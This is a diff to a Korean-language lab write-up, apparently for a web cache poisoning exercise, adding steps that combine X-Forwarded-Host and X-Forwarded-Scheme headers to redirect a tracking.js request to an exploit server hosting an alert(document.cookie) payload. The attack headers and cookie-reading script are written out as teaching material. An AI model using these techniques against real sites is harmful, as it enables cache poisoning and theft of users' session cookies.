@@ -12,13 +12,19 @@
 
 ## 풀이
 
+`X-Forwarded-Host`와 `X-Forwarded-Scheme`를 **함께** 써야 리다이렉트 Location이 공격자 호스트로 바뀐다.
+
+1. `GET /resources/js/tracking.js`를 Repeater로 보낸다. `X-Forwarded-Host`만으로는 효과 없음.
+2. `X-Forwarded-Scheme`를 HTTPS가 아닌 값으로 주면 302로 `https://` 같은 URL로 리다이렉트됨을 확인.
+3. 둘을 함께 넣으면 302 Location이 공격자 호스트를 가리킨다:
+
 ```
-X-Forwarded-Host: COLLABORATOR
+X-Forwarded-Host: YOUR-EXPLOIT-SERVER-ID.exploit-server.net
 X-Forwarded-Scheme: nothttps
 ```
 
-스킴/호스트 조합으로 공격자 자원을 로드하도록 유도.
+4. 익스플로잇 서버 `/resources/js/tracking.js`에 `alert(document.cookie)` 저장 후, 위 헤더로 캐시를 오염시킨다.
 
 ## 포인트
 
-- 단일 헤더로 부족할 때 조합.
+- 두 헤더의 조합이 리다이렉트 대상을 결정 → `tracking.js` 요청을 공격자 서버로 캐시 오염.
